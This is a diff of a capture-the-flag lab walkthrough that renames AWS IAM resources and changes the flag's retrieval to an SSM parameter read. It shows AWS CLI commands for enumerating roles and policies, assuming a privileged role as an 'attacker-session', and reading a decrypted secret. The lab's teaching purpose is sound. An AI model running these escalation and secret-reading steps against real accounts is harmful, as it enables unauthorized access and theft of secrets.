@@ -18,7 +18,7 @@ Assume the lab entry role using the role ARN provided by the lab deployment:
 
 ```bash
 # Replace with your specific role ARN from the deployment output
-ROLE_ARN="arn:aws:iam::ACCOUNT_ID:role/specter-lab-assumerole-entry"
+ROLE_ARN="arn:aws:iam::ACCOUNT_ID:role/aws-lab-assumerole-entry"
 
 # Assume the role and get temporary credentials
 CREDS=$(aws sts assume-role --role-arn "$ROLE_ARN" --role-session-name lab-session --query 'Credentials.[AccessKeyId,SecretAccessKey,SessionToken]' --output text)
@@ -41,7 +41,7 @@ Expected output:
 {
     "UserId": "AROA...:lab-session",
     "Account": "123456789012",
-    "Arn": "arn:aws:sts::123456789012:assumed-role/specter-lab-assumerole-entry/lab-session"
+    "Arn": "arn:aws:sts::123456789012:assumed-role/aws-lab-assumerole-entry/lab-session"
 }
 ```
 
@@ -60,7 +60,7 @@ echo "Current role: $ROLE_NAME"
 aws iam list-role-policies --role-name $ROLE_NAME | jq
 
 # Get the inline policy document
-aws iam get-role-policy --role-name $ROLE_NAME --policy-name specter-lab-assumerole-entry-policy | jq
+aws iam get-role-policy --role-name $ROLE_NAME --policy-name aws-lab-assumerole-entry-policy | jq
 ```
 
 You'll see you have:
@@ -77,14 +77,14 @@ aws iam list-roles --query 'Roles[*].[RoleName,Description]' --output table
 ```
 
 Look for roles that might have elevated permissions. You should see:
-- `specter-lab-assumerole-privileged` - The target role with elevated privileges
+- `aws-lab-assumerole-privileged` - The target role with elevated privileges
 
 ### Step 4: Examine the Privileged Role's Trust Policy
 
 Get details about the privileged role:
 
 ```bash
-ROLE_NAME="specter-lab-assumerole-privileged"
+ROLE_NAME="aws-lab-assumerole-privileged"
 
 aws iam get-role --role-name $ROLE_NAME | jq
 ```
@@ -133,7 +133,7 @@ Expected output:
     },
     "AssumedRoleUser": {
         "AssumedRoleId": "AROA...:attacker-session",
-        "Arn": "arn:aws:sts::123456789012:assumed-role/specter-lab-assumerole-privileged/attacker-session"
+        "Arn": "arn:aws:sts::123456789012:assumed-role/aws-lab-assumerole-privileged/attacker-session"
     }
 }
 ```
@@ -159,7 +159,7 @@ Expected output:
 {
     "UserId": "AROA...:attacker-session",
     "Account": "123456789012",
-    "Arn": "arn:aws:sts::123456789012:assumed-role/specter-lab-assumerole-privileged/attacker-session"
+    "Arn": "arn:aws:sts::123456789012:assumed-role/aws-lab-assumerole-privileged/attacker-session"
 }
 ```
 
@@ -171,14 +171,14 @@ Now with the assumed role credentials, you can verify you have different permiss
 
 ```bash
 # List the policies attached to the privileged role you just assumed
-aws iam list-attached-role-policies --role-name specter-lab-assumerole-privileged | jq
-aws iam list-role-policies --role-name specter-lab-assumerole-privileged | jq
+aws iam list-attached-role-policies --role-name aws-lab-assumerole-privileged | jq
+aws iam list-role-policies --role-name aws-lab-assumerole-privileged | jq
 ```
 
 You can also verify you've gained additional permissions by checking the inline policy:
 
 ```bash
-aws iam get-role-policy --role-name specter-lab-assumerole-privileged --policy-name specter-lab-assumerole-flag-access | jq
+aws iam get-role-policy --role-name aws-lab-assumerole-privileged --policy-name aws-lab-assumerole-flag-access | jq
 ```
 
 ## Capture the Flag
@@ -188,7 +188,7 @@ aws iam get-role-policy --role-name specter-lab-assumerole-privileged --policy-n
 Now with the privileged role's credentials, retrieve the flag:
 
 ```bash
-aws iam get-role --role-name specter-lab-assumerole-flag-holder --query 'Role.Tags[?Key==`flag`].Value' --output text
+aws ssm get-parameter --name /aws-labs/aws-lab/assumerole/flag --with-decryption --query 'Parameter.Value' --output text
 ```
 
 Expected output:
